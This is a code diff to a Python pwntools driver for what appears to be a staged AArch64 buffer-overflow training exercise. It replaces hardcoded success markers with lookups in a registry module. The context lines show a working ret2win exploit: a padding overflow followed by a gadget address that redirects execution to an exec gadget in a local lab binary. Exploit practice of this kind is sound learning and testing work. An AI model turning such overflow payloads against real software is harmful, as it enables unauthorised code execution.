@@ -4,6 +4,8 @@
 """
 from .common import *
 
+from . import marker as stage_marker
+
 from . import normalize
 from .registry import LEVELS
 
@@ -68,14 +70,15 @@ def _run_simple(level: int) -> bool:
         io.shutdown("send")
         out = io.recvall(timeout=5).decode(errors="replace")
         print(out[-300:])
-        return "PWNED_RET2WIN_AARCH64" in out
+        return stage_marker(7) in out
 
     # 段階ごとの execve ガジェット（固有マーカーを出す）。無い段階は共通のもの。
     per_stage = f"gadget_exec_cmd_lv{level}" in elf.symbols
     win = elf.symbols[f"gadget_exec_cmd_lv{level}"] if per_stage else elf.symbols["gadget_exec_cmd"]
-    marker = f"PWNED_AARCH64_LV{level}" if per_stage else "PWNED_AARCH64"
+    # 判定文字列は台帳（registry.py）が唯一の正。段階ごとのガジェットが無いものだけ共通のもの。
+    mark = stage_marker(level) if per_stage else "PWNED_AARCH64"
     raw = p64(win)
-    log.info(f"gadget_exec_cmd = {win:#x} (marker={marker})")
+    log.info(f"gadget_exec_cmd = {win:#x} (marker={mark})")
 
     io = process(f"./{binary}", aslr=use_aslr)
     io.sendline(b"A" * OFFSET + raw)
@@ -94,4 +97,4 @@ def _run_simple(level: int) -> bool:
         log.failure("ガジェットのアドレスに空白バイトが入っている")
         return False
     print(out[-300:])
-    return marker in out
+    return mark in out
